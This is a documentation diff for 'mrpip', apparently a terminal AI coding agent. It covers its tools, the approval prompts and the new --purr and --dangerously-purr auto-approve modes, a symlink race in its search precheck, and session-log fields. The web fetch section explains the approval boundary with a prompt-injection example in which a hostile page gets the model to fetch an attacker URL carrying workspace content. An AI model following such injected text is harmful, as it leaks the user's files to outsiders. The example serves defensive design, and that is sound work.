@@ -12,8 +12,8 @@ mrpip --no-tools                          # text-only chat
 
 Tools are on by default with the Responses protocol (the default
 `api = responses`); with `api = anthropic`, chat is text-only. The workspace
-is the **startup working directory**. It is pinned before settings are
-loaded. Starting mrpip in a directory gives the model read access to it (and
+is the **startup working directory**. Settings are loaded first; the workspace
+is pinned before credentials are required and checked. Starting mrpip in a directory gives the model read access to it (and
 approval-gated `bash`/`edit_file`), so start it where you mean to work.
 
 **Selected workspace data is sent to the remote inference provider:** successful
@@ -133,7 +133,9 @@ with paths relative to the workspace. It's read-only and isn't confirmed, like
   `RIPGREP_CONFIG_PATH`.
 - rg's working directory is the pinned workspace descriptor. A `path` goes
   through the same symlink-free checks as `read_file`. rg's own walk skips
-  hidden, `.gitignore`d and binary files and never follows symlinks.
+  hidden, `.gitignore`d and binary files and does not follow discovered symlinks.
+  This is a precheck, not race-free confinement: rg reopens an explicit path,
+  so a component replaced by a symlink after the check can be followed.
 - Lines are cut at 500 columns. Output is capped at 32 KiB of whole lines, with
   `truncated` set when it hits the cap. The search times out after 30 seconds.
 - No matches is a success with `match_count: 0`. A bad regex, an unknown type or
@@ -141,7 +143,9 @@ with paths relative to the workspace. It's read-only and isn't confirmed, like
 
 ## `bash` (#14)
 
-Every call asks first; the prompt is described in [approvals.md](approvals.md#the-approval-prompt-14-15).
+Every call requests approval. By default you are asked; `--purr` approves unless
+the command guard flags it, and `--dangerously-purr` approves unasked. See
+[approvals.md](approvals.md#the-approval-prompt-14-15) for the prompt and modes.
 
 An approved command runs as `bash -c` in the workspace with stdin closed and
 `MRPIP_API_KEY` removed from its environment, in its
@@ -167,8 +171,9 @@ missing file only. It never overwrites an existing one, and the parent directory
 must already exist. Paths use the same pinned, symlink-free workspace rules as
 `read_file`.
 
-The checks run before you're asked, so you only approve edits that will apply.
-The prompt shows the path and a line diff of the exact old and new text: every
+The checks run before approval is requested, so only applicable edits reach approval.
+By default you are asked; `--purr` and `--dangerously-purr` approve unasked.
+The approval display shows the path and a line diff of the exact old and new text: every
 old line once as `  ` (unchanged) or `- `, every new line once as `  ` or `+ `.
 A new file shows all its lines as `+ `. On a color terminal, `-` lines are red and
 `+` lines green. After approval:
@@ -191,7 +196,8 @@ search service, separate API key or search quota. It is available with tools
 on the Responses protocol; Anthropic chat remains text-only. It does not
 search: the model must know the URL, or find it with `web_search` (below).
 
-- **Asks first**, like `bash`: the exact URL is shown and fetched only on `y`.
+- **Requests approval**: the exact URL is shown. By default it is fetched only
+  on `y` or `yes`; `--purr` and `--dangerously-purr` approve unasked.
   It only reads, but a URL can carry data out (a prompt-injected page could ask
   the model to fetch `https://attacker/?q=<workspace content>`), so approval is
   the boundary. Approved fetches can reach any host your machine can, including
@@ -275,8 +281,9 @@ context; only the report does.
 - **On screen** the crew member's tool lines are nested under the delegation
   and named, e.g. `socks: read_file path="src/main.rs"`. An approval prompt
   for a crew member's action appears right under its tool line.
-- **In the session log** every event line has an `agent` field (`mrpip` or the
-  crew member's name), and each delegation ends with a `transcript` line
+- **In the session log** agent-event lines (`request`, `response`,
+  `assistant_text`, `tool_call`, `tool_result` and `transcript`) have an `agent`
+  field (`mrpip` or the crew member's name). Each delegation ends with a `transcript` line
   holding that crew member's whole history. `/usage` totals include the crew;
   the context gauge counts Mr. Pip's own requests only.
 - The role prompts are `prompts/crew/<name>.md`, compiled in like the others.
